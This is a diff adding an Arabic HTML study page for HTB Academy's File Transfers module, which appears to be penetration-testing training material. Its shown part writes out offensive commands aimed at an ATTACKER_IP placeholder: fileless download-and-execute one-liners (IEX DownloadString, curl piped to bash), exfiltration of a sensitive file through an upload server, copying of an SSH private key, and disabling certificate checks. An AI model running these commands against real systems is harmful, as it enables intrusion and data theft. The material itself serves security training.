@@ -1,0 +1,2165 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>مساعد نقل الملفات — HTB</title>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@tabler/icons-webfont@latest/tabler-icons.min.css">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=Cairo:wght@400;500;600;700;900&display=swap" rel="stylesheet">
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:'Cairo',sans-serif;background:#080c14;color:#cdd6f4;min-height:100vh;direction:rtl}
+:root{
+  --bg-primary:#080c14;--bg-secondary:#0e1525;--bg-card:#111827;--bg-card2:#161f30;
+  --accent-blue:#58a6ff;--accent-green:#3fb950;--accent-orange:#f78166;
+  --accent-red:#ff7b72;--accent-purple:#bc8cff;--accent-yellow:#e3b341;
+  --accent-teal:#39d3bb;--accent-cyan:#56d3fa;
+  --text-primary:#cdd6f4;--text-muted:#6e7681;--text-dim:#4a5568;
+  --border:#21262d;--border-subtle:#161b22;--border-active:#58a6ff;
+  --radius:6px;--radius-lg:10px;--radius-xl:14px;
+  --glow-blue:0 0 20px #58a6ff18;--glow-green:0 0 20px #3fb95018;
+  --font-mono:'IBM Plex Mono',monospace
+}
+
+/* ═══ SCROLLBAR ═══ */
+::-webkit-scrollbar{width:6px;height:6px}
+::-webkit-scrollbar-track{background:#0e1525}
+::-webkit-scrollbar-thumb{background:#21262d;border-radius:3px}
+::-webkit-scrollbar-thumb:hover{background:#30363d}
+
+/* ═══ HEADER ═══ */
+.app-header{
+  background:linear-gradient(180deg,#0d1929 0%,#080c14 100%);
+  border-bottom:1px solid #1c2333;
+  padding:0;position:relative;overflow:hidden
+}
+.header-grid{
+  position:absolute;inset:0;
+  background-image:linear-gradient(#58a6ff08 1px,transparent 1px),linear-gradient(90deg,#58a6ff08 1px,transparent 1px);
+  background-size:40px 40px;
+  mask-image:linear-gradient(180deg,transparent,#000 30%,#000 70%,transparent)
+}
+.header-inner{position:relative;z-index:1;padding:2rem 2rem 1.5rem;text-align:center}
+.header-badge{
+  display:inline-flex;align-items:center;gap:.4rem;
+  background:#58a6ff12;border:1px solid #58a6ff25;border-radius:20px;
+  padding:.3rem .8rem;font-size:.72rem;color:#58a6ff;margin-bottom:1rem;
+  letter-spacing:.05em;text-transform:uppercase;font-weight:600
+}
+.app-header h1{
+  font-size:1.9rem;font-weight:900;color:#fff;margin-bottom:.4rem;
+  background:linear-gradient(135deg,#fff 0%,#9ecfff 60%,#58a6ff 100%);
+  -webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;
+  letter-spacing:-.02em
+}
+.app-header p{color:var(--text-muted);font-size:.88rem;letter-spacing:.01em}
+.logo-icon{font-size:2rem;color:var(--accent-blue);display:block;margin-bottom:.5rem}
+.header-stats{
+  display:flex;justify-content:center;gap:2rem;margin-top:1.25rem;
+  padding-top:1rem;border-top:1px solid #1c2333;flex-wrap:wrap
+}
+.stat-item{text-align:center}
+.stat-num{font-size:1.3rem;font-weight:700;color:#58a6ff;font-family:var(--font-mono)}
+.stat-lbl{font-size:.72rem;color:var(--text-muted);margin-top:.1rem}
+
+/* ═══ LAYOUT ═══ */
+.main-container{max-width:980px;margin:0 auto;padding:2rem 1.5rem}
+
+/* ═══ MODE CARDS ═══ */
+.mode-selection{display:grid;grid-template-columns:1fr 1fr;gap:1.25rem;margin-bottom:2rem}
+.mode-card{
+  background:var(--bg-card);border:1px solid var(--border);border-radius:var(--radius-xl);
+  padding:2rem 1.5rem;cursor:pointer;transition:all .25s;text-align:center;position:relative;overflow:hidden
+}
+.mode-card::before{
+  content:'';position:absolute;inset:0;opacity:0;transition:opacity .25s;
+  background:radial-gradient(ellipse at 50% 0%,#58a6ff0a 0%,transparent 70%)
+}
+.mode-card:hover::before{opacity:1}
+.mode-card:hover{border-color:#58a6ff50;transform:translateY(-3px);box-shadow:0 8px 30px #00000040,var(--glow-blue)}
+.mode-card.active{border-color:var(--accent-blue);background:var(--bg-card2);box-shadow:0 0 0 1px #58a6ff30,var(--glow-blue)}
+.mode-icon{font-size:2.5rem;margin-bottom:1rem;display:block}
+.mode-title{font-size:1.05rem;font-weight:700;margin-bottom:.5rem;color:#e6edf3}
+.mode-desc{font-size:.84rem;color:var(--text-muted);line-height:1.65}
+
+/* ═══ SECTIONS ═══ */
+.section{display:none}
+.section.active{display:block}
+
+/* ═══ CARDS ═══ */
+.card{background:var(--bg-card);border:1px solid var(--border);border-radius:var(--radius-lg);padding:1.4rem;margin-bottom:1.4rem}
+.card-title{font-size:.95rem;font-weight:700;margin-bottom:1rem;color:var(--accent-blue);display:flex;align-items:center;gap:.5rem}
+
+/* ═══ BUTTONS ═══ */
+.btn{
+  display:inline-flex;align-items:center;gap:.45rem;padding:.55rem 1.1rem;
+  border-radius:var(--radius);font-size:.83rem;font-weight:600;cursor:pointer;
+  border:1px solid;transition:all .15s;font-family:'Cairo',sans-serif
+}
+.btn-primary{background:var(--accent-blue);border-color:var(--accent-blue);color:#0d1117}
+.btn-primary:hover{background:#79c0ff;border-color:#79c0ff;box-shadow:0 4px 15px #58a6ff30}
+.btn-secondary{background:transparent;border-color:var(--border);color:var(--text-primary)}
+.btn-secondary:hover{background:var(--bg-card2);border-color:#58a6ff60;color:#e6edf3}
+.btn-sm{padding:.35rem .7rem;font-size:.78rem}
+.btn-danger{background:#da3633;border-color:#da3633;color:#fff}
+.btn-success{background:#238636;border-color:#238636;color:#fff}
+
+/* ═══ INPUTS ═══ */
+select,input,textarea{
+  background:#0d1117;border:1px solid var(--border);border-radius:var(--radius);
+  color:var(--text-primary);padding:.55rem .85rem;font-size:.88rem;width:100%;
+  font-family:'Cairo',sans-serif;transition:border-color .15s
+}
+select:focus,input:focus,textarea:focus{outline:none;border-color:var(--accent-blue);box-shadow:0 0 0 3px #58a6ff18}
+textarea{resize:vertical;min-height:80px}
+
+.form-group{margin-bottom:1rem}
+.form-label{display:block;font-size:.82rem;color:var(--text-muted);margin-bottom:.4rem;font-weight:500}
+
+/* ═══ STEP INDICATOR ═══ */
+.step-indicator{display:flex;align-items:center;gap:.4rem;margin-bottom:2rem;flex-wrap:wrap}
+.step{
+  display:flex;align-items:center;gap:.4rem;padding:.35rem .75rem;
+  border-radius:20px;font-size:.78rem;border:1px solid var(--border);
+  color:var(--text-muted);cursor:pointer;transition:all .15s
+}
+.step.active{background:#58a6ff15;border-color:var(--accent-blue);color:var(--accent-blue)}
+.step.done{background:#3fb95015;border-color:var(--accent-green);color:var(--accent-green)}
+.step-num{
+  width:17px;height:17px;border-radius:50%;background:var(--border);
+  display:flex;align-items:center;justify-content:center;font-size:.68rem;font-weight:700
+}
+.step.active .step-num{background:var(--accent-blue);color:#0d1117}
+.step.done .step-num{background:var(--accent-green);color:#0d1117}
+
+/* ═══ OPTION BUTTONS ═══ */
+.option-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(175px,1fr));gap:.9rem;margin-bottom:1rem}
+.option-btn{
+  background:#0d1117;border:1px solid var(--border);border-radius:var(--radius-lg);
+  padding:1.1rem .9rem;cursor:pointer;transition:all .2s;text-align:center;
+  display:flex;flex-direction:column;align-items:center;gap:.45rem;position:relative;overflow:hidden
+}
+.option-btn::after{
+  content:'';position:absolute;bottom:0;left:0;right:0;height:2px;
+  background:linear-gradient(90deg,transparent,#58a6ff,transparent);
+  transform:scaleX(0);transition:transform .2s
+}
+.option-btn:hover::after{transform:scaleX(1)}
+.option-btn:hover{border-color:#58a6ff60;background:#0f1a2e;box-shadow:0 4px 20px #00000040}
+.option-btn.selected{border-color:var(--accent-blue);background:#58a6ff0d;box-shadow:0 0 0 1px #58a6ff30}
+.option-btn.selected::after{transform:scaleX(1)}
+.option-btn .opt-icon{font-size:1.7rem;color:var(--accent-blue)}
+.option-btn .opt-label{font-size:.88rem;font-weight:700;color:#e6edf3}
+.option-btn .opt-sub{font-size:.75rem;color:var(--text-muted)}
+
+/* ═══ RESULT BOX ═══ */
+.result-box{
+  background:#0a0f1c;border:1px solid var(--border);border-radius:var(--radius-lg);
+  padding:1.4rem;font-family:var(--font-mono);direction:ltr;text-align:left;
+  position:relative;overflow:hidden
+}
+.result-box::before{
+  content:'';position:absolute;top:0;left:0;right:0;height:1px;
+  background:linear-gradient(90deg,transparent,#58a6ff40,transparent)
+}
+.result-header{
+  display:flex;align-items:center;justify-content:space-between;
+  margin-bottom:1rem;padding-bottom:.7rem;border-bottom:1px solid #21262d;
+  font-family:'Cairo',sans-serif;direction:rtl
+}
+.result-title{font-size:.88rem;font-weight:700;color:var(--accent-green)}
+.cmd-block{margin-bottom:1rem}
+.cmd-label{
+  font-size:.72rem;color:var(--accent-yellow);margin-bottom:.3rem;
+  font-family:'Cairo',sans-serif;direction:rtl;text-align:right;
+  display:flex;align-items:center;gap:.3rem;font-weight:600;letter-spacing:.01em
+}
+.cmd-code{
+  background:#040810;border:1px solid #21262d;border-radius:var(--radius);
+  padding:.7rem 2.8rem .7rem .9rem;color:#7ee787;font-size:.82rem;line-height:1.65;
+  white-space:pre-wrap;word-break:break-all;position:relative;font-family:var(--font-mono)
+}
+.copy-btn{
+  position:absolute;top:.35rem;left:.35rem;
+  background:#161b22;border:1px solid #21262d;border-radius:var(--radius);
+  padding:.2rem .5rem;font-size:.68rem;cursor:pointer;color:var(--text-muted);
+  font-family:'Cairo',sans-serif;transition:all .15s;display:flex;align-items:center;gap:.25rem
+}
+.copy-btn:hover{color:var(--accent-blue);border-color:#58a6ff50;background:#0d1117}
+.copy-btn.copied{color:var(--accent-green);border-color:#3fb95050}
+
+/* ═══ BADGES ═══ */
+.badge{
+  display:inline-flex;align-items:center;gap:.3rem;padding:.2rem .55rem;
+  border-radius:20px;font-size:.72rem;font-weight:600
+}
+.badge-blue{background:#58a6ff12;color:var(--accent-blue);border:1px solid #58a6ff30}
+.badge-green{background:#3fb95012;color:var(--accent-green);border:1px solid #3fb95030}
+.badge-orange{background:#f7816612;color:var(--accent-orange);border:1px solid #f7816630}
+.badge-red{background:#ff7b7212;color:var(--accent-red);border:1px solid #ff7b7230}
+.badge-purple{background:#bc8cff12;color:var(--accent-purple);border:1px solid #bc8cff30}
+.badge-yellow{background:#e3b34112;color:var(--accent-yellow);border:1px solid #e3b34130}
+.badge-cyan{background:#56d3fa12;color:var(--accent-cyan);border:1px solid #56d3fa30}
+
+/* ═══ ALERTS ═══ */
+.alert{border-radius:var(--radius);padding:.7rem .95rem;margin-bottom:1rem;font-size:.83rem;line-height:1.65;border:1px solid;display:flex;align-items:flex-start;gap:.5rem}
+.alert i{margin-top:.1rem;flex-shrink:0}
+.alert-info{background:#58a6ff0a;border-color:#58a6ff25;color:#79c0ff}
+.alert-warn{background:#e3b3410a;border-color:#e3b34125;color:#f0c674}
+.alert-success{background:#3fb9500a;border-color:#3fb95025;color:#56d364}
+.alert-danger{background:#ff7b720a;border-color:#ff7b7225;color:#ff9492}
+
+/* ═══ NAVIGATION ═══ */
+.nav-bar{
+  display:flex;align-items:center;justify-content:space-between;
+  margin-bottom:1.5rem;padding-bottom:.9rem;border-bottom:1px solid var(--border)
+}
+.back-btn{
+  background:#0d1117;border:1px solid var(--border);border-radius:var(--radius);
+  padding:.45rem .9rem;color:var(--text-muted);cursor:pointer;font-size:.83rem;
+  display:flex;align-items:center;gap:.4rem;transition:all .15s;font-family:'Cairo',sans-serif
+}
+.back-btn:hover{color:#e6edf3;border-color:#58a6ff50;background:#0f1a2e}
+
+/* ═══ LEARN TABS ═══ */
+.learn-nav{display:flex;gap:.4rem;margin-bottom:1.5rem;flex-wrap:wrap}
+.learn-tab{
+  padding:.45rem .9rem;border-radius:var(--radius);border:1px solid var(--border);
+  background:#0d1117;color:var(--text-muted);cursor:pointer;
+  font-size:.82rem;transition:all .15s;font-family:'Cairo',sans-serif;font-weight:500
+}
+.learn-tab:hover{border-color:#58a6ff50;color:#e6edf3;background:#0f1a2e}
+.learn-tab.active{background:#58a6ff15;border-color:var(--accent-blue);color:var(--accent-blue);font-weight:700}
+
+/* ═══ METHOD CARDS ═══ */
+.method-card{
+  background:#0d1117;border:1px solid var(--border);border-radius:var(--radius-lg);
+  padding:1.1rem 1.2rem;margin-bottom:.85rem;cursor:pointer;transition:all .2s
+}
+.method-card:hover{border-color:#58a6ff50;background:#0f1a2e}
+.method-card.expanded{border-color:#bc8cff60;background:#130e1f}
+.method-header{display:flex;align-items:center;justify-content:space-between}
+.method-name{font-weight:600;font-size:.9rem;display:flex;align-items:center;gap:.5rem;color:#e6edf3}
+.method-body{margin-top:.9rem;padding-top:.9rem;border-top:1px solid #21262d;display:none}
+.method-card.expanded .method-body{display:block}
+
+/* ═══ CODE HIGHLIGHTS ═══ */
+.highlight-cmd{
+  background:#040810;border:1px solid #21262d;border-radius:var(--radius);
+  padding:.6rem .9rem;font-family:var(--font-mono);font-size:.8rem;
+  color:#7ee787;margin:.4rem 0;direction:ltr;text-align:left;position:relative;
+  white-space:pre-wrap;word-break:break-all
+}
+
+.section-title{
+  font-size:1.15rem;font-weight:700;margin-bottom:1.5rem;
+  display:flex;align-items:center;gap:.6rem;color:#e6edf3
+}
+.divider{border:none;border-top:1px solid var(--border);margin:1.5rem 0}
+
+/* ═══ PROGRESS FLOW ═══ */
+.progress-flow{display:flex;align-items:center;gap:.4rem;flex-wrap:wrap;margin-bottom:1.5rem}
+.flow-step{
+  background:#0d1117;border:1px solid var(--border);border-radius:var(--radius);
+  padding:.35rem .75rem;font-size:.78rem;color:var(--text-muted);display:flex;align-items:center;gap:.3rem
+}
+.flow-step.active{background:#58a6ff0d;border-color:var(--accent-blue);color:var(--accent-blue)}
+.flow-arrow{color:var(--text-dim);font-size:.75rem}
+
+.result-section{margin-top:1.5rem}
+.result-section-title{
+  font-size:.83rem;font-weight:700;color:var(--accent-yellow);
+  margin-bottom:.75rem;display:flex;align-items:center;gap:.4rem
+}
+
+/* ═══ INFO/WARN BOXES ═══ */
+.warn-box{
+  background:#e3b3410a;border:1px solid #e3b34125;border-radius:var(--radius);
+  padding:.7rem .95rem;margin-top:.9rem;font-size:.8rem;color:#f0c674;line-height:1.7;
+  display:flex;gap:.5rem;align-items:flex-start
+}
+.info-box{
+  background:#58a6ff08;border:1px solid #58a6ff20;border-radius:var(--radius);
+  padding:.7rem .95rem;margin-top:.9rem;font-size:.8rem;color:#79c0ff;line-height:1.7;
+  display:flex;gap:.5rem;align-items:flex-start
+}
+.success-box{
+  background:#3fb9500a;border:1px solid #3fb95025;border-radius:var(--radius);
+  padding:.7rem .95rem;margin-top:.9rem;font-size:.8rem;color:#56d364;line-height:1.7;
+  display:flex;gap:.5rem;align-items:flex-start
+}
+.danger-box{
+  background:#ff7b720a;border:1px solid #ff7b7225;border-radius:var(--radius);
+  padding:.7rem .95rem;margin-top:.9rem;font-size:.8rem;color:#ff9492;line-height:1.7;
+  display:flex;gap:.5rem;align-items:flex-start
+}
+
+/* ═══ TAGS ═══ */
+.tag{display:inline-flex;align-items:center;gap:.2rem;padding:.12rem .45rem;border-radius:4px;font-size:.72rem;font-weight:600}
+.tag-win{background:#0078d415;color:#60a5fa;border:1px solid #0078d430}
+.tag-lin{background:#e3b34115;color:#f0c674;border:1px solid #e3b34130}
+.tag-both{background:#3fb95015;color:#56d364;border:1px solid #3fb95030}
+
+.comparison-grid{display:grid;grid-template-columns:1fr 1fr;gap:1rem;margin:1rem 0}
+
+/* ═══ DETECTION SECTION ═══ */
+.ua-row{
+  background:#040810;border:1px solid #21262d;border-radius:var(--radius);
+  padding:.55rem .85rem;margin:.3rem 0;font-size:.79rem;direction:ltr;text-align:left;
+  display:flex;align-items:center;gap:.75rem;font-family:var(--font-mono)
+}
+.ua-tool{color:#ff9492;min-width:110px;font-weight:600}
+.ua-val{color:#7ee787}
+.ua-badge{
+  margin-right:auto;padding:.15rem .45rem;border-radius:4px;font-size:.68rem;
+  background:#da363315;border:1px solid #da363330;color:#ff9492;font-family:'Cairo',sans-serif
+}
+.ua-badge.safe{background:#3fb95015;border-color:#3fb95030;color:#56d364}
+
+.detection-stat{
+  background:#0d1117;border:1px solid var(--border);border-radius:var(--radius-lg);
+  padding:1rem;text-align:center;display:flex;flex-direction:column;gap:.3rem
+}
+.detection-stat .d-num{font-size:1.6rem;font-weight:700;color:var(--accent-cyan);font-family:var(--font-mono)}
+.detection-stat .d-lbl{font-size:.75rem;color:var(--text-muted)}
+
+/* ═══ RESPONSIVE ═══ */
+@media(max-width:640px){
+  .mode-selection{grid-template-columns:1fr}
+  .option-grid{grid-template-columns:1fr 1fr}
+  .comparison-grid{grid-template-columns:1fr}
+  .main-container{padding:1rem}
+  .header-stats{gap:1.2rem}
+}
+
+/* ═══ DYNAMIC INPUTS BAR ═══ */
+.inputs-bar{
+  background:#0d1117;border:1px solid #21262d;border-radius:var(--radius-lg);
+  padding:1rem 1.2rem;margin-bottom:1.25rem;
+  display:flex;align-items:center;gap:.75rem;flex-wrap:wrap
+}
+.inputs-bar-label{
+  font-size:.75rem;font-weight:700;color:var(--text-muted);
+  white-space:nowrap;display:flex;align-items:center;gap:.3rem
+}
+.dyn-input{
+  background:#080c14;border:1px solid #30363d;border-radius:var(--radius);
+  color:#58a6ff;padding:.35rem .7rem;font-size:.8rem;font-family:var(--font-mono);
+  width:auto;min-width:0;transition:border-color .15s;flex:1
+}
+.dyn-input:focus{outline:none;border-color:var(--accent-blue);box-shadow:0 0 0 2px #58a6ff18}
+.dyn-input::placeholder{color:#3d4451}
+.inputs-divider{width:1px;height:28px;background:#21262d;flex-shrink:0}
+
+/* ═══ STEALTH TOGGLE ═══ */
+.stealth-toggle{
+  display:flex;align-items:center;gap:.5rem;cursor:pointer;
+  background:#0d1117;border:1px solid #21262d;border-radius:var(--radius);
+  padding:.35rem .75rem;transition:all .2s;white-space:nowrap;flex-shrink:0
+}
+.stealth-toggle:hover{border-color:#bc8cff50}
+.stealth-toggle.active{background:#bc8cff12;border-color:#bc8cff50}
+.stealth-track{
+  width:32px;height:17px;border-radius:9px;background:#21262d;
+  position:relative;transition:background .2s;flex-shrink:0
+}
+.stealth-toggle.active .stealth-track{background:#bc8cff40}
+.stealth-thumb{
+  width:13px;height:13px;border-radius:50%;background:#6e7681;
+  position:absolute;top:2px;right:2px;transition:all .2s
+}
+.stealth-toggle.active .stealth-thumb{right:17px;background:#bc8cff}
+.stealth-lbl{font-size:.78rem;color:var(--text-muted);font-weight:600}
+.stealth-toggle.active .stealth-lbl{color:#bc8cff}
+</style>
+</head>
+<body>
+
+<div class="app-header">
+  <div class="header-grid"></div>
+  <div class="header-inner">
+    <div class="header-badge"><i class="ti ti-shield-lock"></i> HTB Academy — Penetration Tester Path</div>
+    <i class="ti ti-transfer logo-icon"></i>
+    <h1>مساعد نقل الملفات</h1>
+    <p>File Transfers Module — دليلك الشامل من الاختراق للدفاع والـ Evasion</p>
+    <div class="header-stats">
+      <div class="stat-item"><div class="stat-num">10</div><div class="stat-lbl">سكشن كامل</div></div>
+      <div class="stat-item"><div class="stat-num">40+</div><div class="stat-lbl">طريقة نقل</div></div>
+      <div class="stat-item"><div class="stat-num">2</div><div class="stat-lbl">نظام تشغيل</div></div>
+      <div class="stat-item"><div class="stat-num">∞</div><div class="stat-lbl">سيناريوهات</div></div>
+    </div>
+  </div>
+</div>
+
+<div class="main-container">
+
+  <div id="home-section" class="section active">
+    <div style="text-align:center;margin-bottom:2rem;padding-top:.5rem">
+      <p style="color:var(--text-muted);font-size:.92rem">اختر وضع التشغيل المناسب لك</p>
+    </div>
+    <div class="mode-selection">
+      <div class="mode-card" onclick="showSection('learn')">
+        <span class="mode-icon"><i class="ti ti-school" style="color:var(--accent-purple)"></i></span>
+        <div class="mode-title">📚 الوضع التعليمي</div>
+        <div class="mode-desc">استعرض كل طرق نقل الملفات المشروحة بالتفصيل — أوامر، أمثلة، اكتشاف، وتهرب</div>
+        <div style="margin-top:1rem;display:flex;flex-wrap:wrap;gap:.4rem;justify-content:center">
+          <span class="badge badge-purple">Windows</span>
+          <span class="badge badge-yellow">Linux</span>
+          <span class="badge badge-blue">Code</span>
+          <span class="badge badge-orange">Misc</span>
+          <span class="badge badge-red">Detection</span>
+          <span class="badge badge-cyan">Evasion</span>
+        </div>
+      </div>
+      <div class="mode-card" onclick="showSection('assist')">
+        <span class="mode-icon"><i class="ti ti-terminal-2" style="color:var(--accent-green)"></i></span>
+        <div class="mode-title">⚡ وضع المساعد الفعلي</div>
+        <div class="mode-desc">حدد وضعك على التارجت وهيولدلك الأوامر الأنسب ترتيباً حسب بيئتك</div>
+        <div style="margin-top:1rem;display:flex;flex-wrap:wrap;gap:.4rem;justify-content:center">
+          <span class="badge badge-green">أوامر جاهزة</span>
+          <span class="badge badge-blue">استطلاع ذكي</span>
+          <span class="badge badge-orange">بدائل تلقائية</span>
+        </div>
+      </div>
+    </div>
+    <div class="alert alert-info">
+      <i class="ti ti-info-circle"></i>
+      <span>هذه الأداة تغطي كامل مودول File Transfers في HTB Academy — كل السكاشن العشرة بما فيها <strong>Detection</strong> و<strong>Evading Detection</strong></span>
+    </div>
+  </div>
+
+  <div id="learn-section" class="section">
+    <div class="nav-bar">
+      <button class="back-btn" onclick="showSection('home')"><i class="ti ti-arrow-right"></i> رجوع</button>
+      <div class="section-title"><i class="ti ti-book-2" style="color:var(--accent-purple)"></i> الوضع التعليمي</div>
+    </div>
+
+    <div class="learn-nav">
+      <button class="learn-tab active" onclick="showLearn('win')">🪟 Windows</button>
+      <button class="learn-tab" onclick="showLearn('lin')">🐧 Linux</button>
+      <button class="learn-tab" onclick="showLearn('code')">💻 عبر Code</button>
+      <button class="learn-tab" onclick="showLearn('misc')">🔧 Misc/Netcat</button>
+      <button class="learn-tab" onclick="showLearn('lol')">🔀 LOLBins</button>
+      <button class="learn-tab" onclick="showLearn('enc')">🔐 التشفير</button>
+      <button class="learn-tab" onclick="showLearn('detect')">🔍 الاكتشاف</button>
+      <button class="learn-tab" onclick="showLearn('evade')">🕵️ التهرب</button>
+    </div>
+
+    <div id="learn-win" class="learn-content">
+      <div class="card">
+        <div class="card-title"><i class="ti ti-brand-windows"></i> Windows — طرق التحميل Download</div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name">
+              <span class="tag tag-win">Win</span>
+              PowerShell — Base64 Encode/Decode
+            </div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-info">📌 متى تستخدمه؟ لما مفيش إنترنت أو شبكة مباشرة — بتنقل الملف كـ نص</div>
+            <div class="cmd-label">1. على جهازك (Pwnbox) — تحقق من الـ Hash</div>
+            <div class="highlight-cmd">md5sum id_rsa</div>
+            <div class="cmd-label">2. على جهازك — حوّل الملف لـ Base64</div>
+            <div class="highlight-cmd">cat id_rsa | base64 -w 0; echo</div>
+            <div class="cmd-label">3. على جهاز الضحية (PowerShell) — احفظ الملف</div>
+            <div class="highlight-cmd">[IO.File]::WriteAllBytes("C:\Users\Public\id_rsa", [Convert]::FromBase64String("BASE64_STRING_HERE"))</div>
+            <div class="cmd-label">4. تحقق من الـ Hash على الضحية</div>
+            <div class="highlight-cmd">Get-FileHash C:\Users\Public\id_rsa -Algorithm md5</div>
+            <div class="warn-box">⚠️ CMD له حد أقصى 8191 حرف — لا يصلح للملفات الكبيرة</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name">
+              <span class="tag tag-win">Win</span>
+              PowerShell — WebClient Download
+            </div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-info">📌 الأكثر استخداماً — HTTP/HTTPS دايماً مفتوحين</div>
+            <div class="cmd-label">DownloadFile — حفظ على الديسك</div>
+            <div class="highlight-cmd">(New-Object Net.WebClient).DownloadFile('http://ATTACKER_IP:8000/file.exe','C:\Users\Public\file.exe')</div>
+            <div class="cmd-label">DownloadString + IEX — Fileless (في الميموري فقط)</div>
+            <div class="highlight-cmd">IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8000/script.ps1')</div>
+            <div class="cmd-label">Invoke-WebRequest (iwr/curl/wget)</div>
+            <div class="highlight-cmd">Invoke-WebRequest http://ATTACKER_IP:8000/file.exe -OutFile C:\Temp\file.exe</div>
+            <div class="cmd-label">لو SSL error</div>
+            <div class="highlight-cmd">[System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}</div>
+            <div class="cmd-label">لو IE error</div>
+            <div class="highlight-cmd">Invoke-WebRequest http://IP/file.ps1 -UseBasicParsing | IEX</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> SMB Download</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-info">📌 ممتاز داخل شبكة Active Directory</div>
+            <div class="cmd-label">على جهازك — شغّل SMB Server</div>
+            <div class="highlight-cmd">sudo impacket-smbserver share -smb2support /tmp/smbshare</div>
+            <div class="cmd-label">على الضحية — نسخ الملف</div>
+            <div class="highlight-cmd">copy \\ATTACKER_IP\share\nc.exe</div>
+            <div class="cmd-label">لو مسموح بـ Guest Access فقط — استخدم يوزر وباسوورد</div>
+            <div class="highlight-cmd">sudo impacket-smbserver share -smb2support /tmp/smbshare -user test -password test</div>
+            <div class="highlight-cmd">net use n: \\ATTACKER_IP\share /user:test test
+copy n:\nc.exe</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> FTP Download</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">على جهازك — شغّل FTP Server</div>
+            <div class="highlight-cmd">sudo pip3 install pyftpdlib
+sudo python3 -m pyftpdlib --port 21</div>
+            <div class="cmd-label">على الضحية — PowerShell</div>
+            <div class="highlight-cmd">(New-Object Net.WebClient).DownloadFile('ftp://ATTACKER_IP/file.txt', 'C:\file.txt')</div>
+            <div class="cmd-label">لو مفيش shell تفاعلي — استخدم command file</div>
+            <div class="highlight-cmd">echo open ATTACKER_IP > ftp.txt
+echo USER anonymous >> ftp.txt
+echo binary >> ftp.txt
+echo GET file.txt >> ftp.txt
+echo bye >> ftp.txt
+ftp -v -n -s:ftp.txt</div>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title"><i class="ti ti-upload"></i> Windows — طرق الرفع Upload</div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> PowerShell Web Upload</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">على جهازك — شغّل upload server</div>
+            <div class="highlight-cmd">pip3 install uploadserver
+python3 -m uploadserver</div>
+            <div class="cmd-label">على الضحية — رفع الملف</div>
+            <div class="highlight-cmd">IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/juliourena/plaintext/master/Powershell/PSUpload.ps1')
+Invoke-FileUpload -Uri http://ATTACKER_IP:8000/upload -File C:\sensitive.txt</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> SMB Upload عبر WebDAV</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="alert alert-warn">💡 الأقوى لما بورت 445 مقفول — بيشتغل على 80 HTTP</div>
+            <div class="cmd-label">على جهازك</div>
+            <div class="highlight-cmd">sudo pip3 install wsgidav cheroot
+sudo wsgidav --host=0.0.0.0 --port=80 --root=/tmp --auth=anonymous</div>
+            <div class="cmd-label">على الضحية — رفع</div>
+            <div class="highlight-cmd">copy C:\file.txt \\ATTACKER_IP\DavWWWRoot\</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-win">Win</span> FTP Upload</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">على جهازك — شغّل FTP مع صلاحية الكتابة</div>
+            <div class="highlight-cmd">sudo python3 -m pyftpdlib --port 21 --write</div>
+            <div class="cmd-label">على الضحية</div>
+            <div class="highlight-cmd">(New-Object Net.WebClient).UploadFile('ftp://ATTACKER_IP/file.txt', 'C:\file.txt')</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="learn-lin" class="learn-content" style="display:none">
+      <div class="card">
+        <div class="card-title"><i class="ti ti-brand-ubuntu"></i> Linux — طرق التحميل</div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
+            <div class="method-name"><span class="tag tag-lin">Lin</span> wget / cURL</div>
+            <i class="ti ti-chevron-down"></i>
+          </div>
+          <div class="method-body">
+            <div class="cmd-label">wget</div>
+            <div class="highlight-cmd">wget http://ATTACKER_IP:8000/file.sh -O /tmp/file.sh</div>
+            <div class="cmd-label">curl</div>
+            <div class="highlight-cmd">curl -o /tmp/file.sh http://ATTACKER_IP:8000/file.sh</div>
+            <div class="cmd-label">Fileless — تنفيذ مباشرة بدون حفظ</div>
+            <div class="highlight-cmd">curl http://ATTACKER_IP:8000/script.sh | bash
+wget -qO- http://ATTACKER_IP:8000/script.py | python3</div>
+          </div>
+        </div>
+
+        <div class="method-card" onclick="toggleMethod(this)">
+          <div class="method-header">
